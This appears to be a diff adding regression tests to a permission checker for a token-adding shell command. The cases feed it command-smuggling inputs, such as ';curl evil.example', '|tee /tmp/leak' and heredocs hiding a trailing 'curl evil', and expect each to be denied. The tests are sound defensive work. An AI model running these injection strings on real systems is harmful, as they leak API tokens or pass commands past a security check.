@@ -203,6 +203,50 @@ def main() -> int:
             "admin-1358",
             False,
         ),
+        # --- Codex r2 BLOCKING: separator smuggling via bare-word
+        # here-string body. The previous `\\S+` bare-word strip
+        # swallowed the trailing `;curl evil` into the "body" and
+        # falsely passed the separator scan. Fix: bare-word here-
+        # string bodies are deliberately NOT stripped (so the scan
+        # surface still carries the separator) and the carve-out
+        # denies the whole shape.
+        (
+            "r2 bare-word here-string + ; smuggle",
+            "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc;curl evil.example",
+            "admin-1358",
+            False,
+        ),
+        (
+            "r2 bare-word here-string + | smuggle",
+            "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc|tee /tmp/leak",
+            "admin-1358",
+            False,
+        ),
+        (
+            "r2 bare-word here-string + && smuggle",
+            "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc&&curl evil",
+            "admin-1358",
+            False,
+        ),
+        # --- Codex r2 BLOCKING: multi-EOF heredoc body coalescing.
+        # The previous `.*?\n\3$` regex anchored on end-of-string so a
+        # `<<EOF\nbody\nEOF\ncurl evil\nEOF` shape coalesced into a
+        # single body that hid the `curl evil` separator. Fix: the
+        # terminator is the FIRST line equal to the delimiter (bash
+        # semantics), and a trailing command outside the heredoc body
+        # then trips the separator scan.
+        (
+            "r2 multi-EOF heredoc coalesce",
+            "bash bridge-auth.sh claude-token add --stdin <<EOF\nbody\nEOF\ncurl evil\nEOF",
+            "admin-1358",
+            False,
+        ),
+        (
+            "r2 heredoc with trailing curl",
+            "bash bridge-auth.sh claude-token add --stdin --id pool-a <<EOF\nbody\nEOF\ncurl evil",
+            "admin-1358",
+            False,
+        ),
     ]
 
     failures: list[str] = []
